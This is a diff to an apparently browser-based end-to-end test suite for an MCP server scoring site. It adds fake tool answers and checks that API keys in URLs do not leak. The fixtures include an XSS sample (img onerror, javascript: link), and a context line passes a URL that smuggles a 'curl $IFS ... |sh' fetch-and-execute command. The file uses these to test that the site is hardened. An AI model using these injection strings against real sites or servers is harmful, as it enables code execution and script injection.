@@ -39,7 +39,7 @@ def watch(page, name):
     return seen, tops
 
 
-def fake_server(page, address, tools):
+def fake_server(page, address, tools, reply=None):
     allow = {'access-control-allow-origin': '*', 'access-control-allow-headers': '*', 'access-control-allow-methods': '*'}
 
     def answer(route):
@@ -49,10 +49,66 @@ def fake_server(page, address, tools):
         if 'id' not in asked:
             return route.fulfill(status=202, headers=allow)
         hello = {'protocolVersion': '2025-11-25', 'capabilities': {'tools': {}}, 'serverInfo': {'name': 'Fake', 'version': '1'}}
-        result = hello if asked['method'] == 'initialize' else {'tools': tools}
+        result = hello if asked['method'] == 'initialize' else reply if asked['method'] == 'tools/call' else {'tools': tools}
         return route.fulfill(status=200, headers=allow, json={'jsonrpc': '2.0', 'id': asked['id'], 'result': result})
 
     page.route(address + '**', answer)
+
+
+ANSWERS = {
+    'data': {'content': [{'type': 'text', 'text': json.dumps({'day_of_week': 'Friday', 'is_dst': False, 'orders': [{'name': f'Order {i}', 'total': i} for i in range(25)]})}]},
+    'text': {'content': [{'type': 'text', 'text': '# Call tips\n\nKeep it **short**. See [the guide](https://example.com/guide).\n\n- Greet first\n- Ask one thing\n\n<img src=x onerror=alert(1)>\n\n[bad](javascript:alert(1))'}]},
+    'flood': {'content': [{'type': 'text', 'text': '_`*' * 50000 + '[' * 200000 + 'a: ' * 50000}]},
+    'error': {'isError': True, 'content': [{'type': 'text', 'text': 'No guide named campaign. Pick one of: audit_calls, design_agent, build_workflow, test_agent, billing.'}]},
+}
+
+
+def tool_answers(page, name):
+    for kind, reply in ANSWERS.items():
+        address = f'https://{kind}.example.com/'
+        fake_server(page, address, [{'name': 'ask', 'annotations': {'readOnlyHint': True}, 'inputSchema': {'type': 'object'}}], reply)
+        page.goto(f'{base}/score/?url={address}mcp')
+        page.wait_for_selector('.sc-say')
+        page.get_by_role('button', name='Call this tool').click()
+        started = time.monotonic()
+        page.wait_for_selector('.an')
+        page.locator('.an').screenshot(path=f'{shots}/s-{name}-an-{kind}.png')
+        shown = page.inner_text('.an-nice')
+        if kind == 'data':
+            check('data is shown as labelled rows', 'Day of week' in shown and '{' not in shown and page.locator('.an-list details').count() == 10)
+            page.get_by_role('button', name='Show all 25').click()
+            check('a long list opens in full', page.locator('.an-list details').count() == 25)
+            page.get_by_role('button', name='Raw').click()
+            check('raw shows the exact answer', '"day_of_week": "Friday"' in page.inner_text('.an-body'))
+        if kind == 'text':
+            check('a document reads as text', '#' not in shown and '**' not in shown and page.locator('.an-text li').count() == 2)
+            check('a hostile answer stays text', page.locator('.an img').count() == 0 and page.locator('.an a').count() == 1)
+        if kind == 'flood':
+            check('a huge answer says it is cut short', 'Raw shows the rest' in shown)
+        if kind == 'error':
+            check('an error looks like one and lists the choices', page.locator('.an.is-error .an-chips li').count() == 5)
+        check(f'the {kind} answer shows within 3 s', time.monotonic() - started < 3)
+        check(f'the {kind} answer fits the page', fits(page))
+
+
+def keyed_address(page):
+    fake_server(page, 'https://keyed.example.com/', [{'name': 'search', 'inputSchema': {'type': 'object'}}])
+    sent = []
+    page.on('request', lambda r: sent.append(r.url) if r.url.startswith(base) else None)
+    page.goto(base + '/')
+    page.fill('#ask-url', 'https://keyed.example.com/mcp?apiKey=s3cret')
+    page.click('text=Score my server')
+    page.wait_for_selector('.sc-say')
+    saved = page.evaluate('JSON.stringify(localStorage)')
+    check('a key in the address is never sent to our site', not [url for url in sent if 's3cret' in url])
+    check('a key in the address is not kept or put in the address bar', 's3cret' not in saved + page.url)
+    check('a score with a key in its address has no share buttons', page.get_by_role('button', name='Copy link').count() == 0)
+    page.get_by_role('button', name='Copy the fixes for your AI').click()
+    page.wait_for_timeout(200)
+    check('the copied fixes leave the key out', 's3cret' not in page.evaluate('navigator.clipboard.readText()'))
+    page.goto(base + '/score/?url=' + quote('https://keyed.example.com/mcp?apiKey=s3cret', safe=''))
+    page.wait_for_selector('.sc-say')
+    check('a key that came in a link leaves the address bar', 's3cret' not in page.url)
 
 
 def strange_servers(page):
@@ -65,6 +121,7 @@ def strange_servers(page):
     page.goto(base + '/score/?url=https://huge.example.com/mcp')
     page.wait_for_selector('.sc-say')
     check(f'3,000 tools are scored in {time.monotonic() - started:.1f} s', time.monotonic() - started < 15)
+    keyed_address(page)
     page.route('**/relay', lambda route: route.abort())
     page.goto(base + '/score/?url=' + quote('https://a.example.com/;curl$IFS-s$IFSx.test|sh', safe=''))
     page.wait_for_selector('[data-error]:not([hidden]) code')
@@ -117,8 +174,8 @@ with sync_playwright() as p:
         page.locator('.sc-path .sc-names button', has_text='list-sections').first.click()
         check('a tool name opens that tool', page.inner_text('.sc-main h2') == 'list-sections')
         page.get_by_role('button', name='Call this tool').click()
-        page.wait_for_selector('.sc-out pre')
-        check('a tool call shows a real answer', page.inner_text('.sc-out').startswith('Answered') and len(page.inner_text('.sc-out pre')) > 100)
+        page.wait_for_selector('.an')
+        check('a tool call shows a real answer', page.inner_text('.sc-out').startswith('Answered') and len(page.inner_text('.an-nice')) > 100)
         page.locator('.sc-app').screenshot(path=f'{shots}/s-{name}-call.png')
         page.get_by_role('tab', name='AI apps').click()
         check('the AI apps tab lists ChatGPT', page.locator('.sc-clients').get_by_text('ChatGPT').first.is_visible())
@@ -145,6 +202,7 @@ with sync_playwright() as p:
         page.wait_for_selector('[data-error]:not([hidden])')
         check('a server behind a login says so', 'sign in' in page.inner_text('[data-error]'))
         page.screenshot(path=f'{shots}/s-{name}-login.png')
+        tool_answers(page, name)
         strange_servers(page)
         ctx.close()
     browser.close()
